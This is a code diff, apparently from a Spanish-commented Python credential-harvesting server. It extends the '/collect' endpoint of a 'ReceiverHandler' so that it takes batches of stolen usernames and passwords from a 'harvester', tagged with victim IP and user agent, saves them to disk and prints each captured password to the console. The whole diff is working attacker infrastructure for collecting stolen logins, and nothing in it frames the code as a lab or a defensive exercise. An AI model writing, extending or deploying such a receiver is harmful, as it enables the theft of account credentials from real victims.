@@ -102,23 +102,27 @@ class ReceiverHandler(BaseHTTPRequestHandler):
                 data = {"raw": body.decode()}
 
         # ---- Endpoint: captura de credenciales de login ----
+        # Acepta captura simple o lote {"batch": [...]} (buffer del harvester)
         if path == "/collect":
-            entry = {
-                "timestamp": timestamp,
-                "source_ip": source_ip,
-                "username": data.get("username", ""),
-                "password": data.get("password", ""),
-                "victim_ip": data.get("victim_ip", ""),
-                "user_agent": data.get("user_agent", ""),
-                "extra": data
-            }
-            captured["credentials"].append(entry)
+            items = data.get("batch") if isinstance(data.get("batch"), list) else [data]
+            for item in items:
+                entry = {
+                    "timestamp": timestamp,
+                    "source_ip": source_ip,
+                    "username": item.get("username", ""),
+                    "password": item.get("password", ""),
+                    "victim_ip": item.get("victim_ip", ""),
+                    "user_agent": item.get("user_agent", ""),
+                    "extra": item
+                }
+                captured["credentials"].append(entry)
             save_to_disk()
 
-            print(f"\n\033[92m[+] CREDENCIAL CAPTURADA!\033[0m")
-            print(f"    Usuario   : \033[93m{entry['username']}\033[0m")
-            print(f"    Password  : \033[91m{entry['password']}\033[0m")
-            print(f"    IP Víctima: {entry['victim_ip']}")
+            print(f"\n\033[92m[+] {len(items)} CAPTURA(S) RECIBIDA(S)\033[0m")
+            for entry in captured["credentials"][-len(items):]:
+                print(f"    Usuario   : \033[93m{entry['username']}\033[0m  "
+                      f"Password: \033[91m{entry['password']}\033[0m  "
+                      f"IP: {entry['victim_ip']}")
             print(f"    Timestamp : {timestamp}\n")
 
             self.send_response(200)
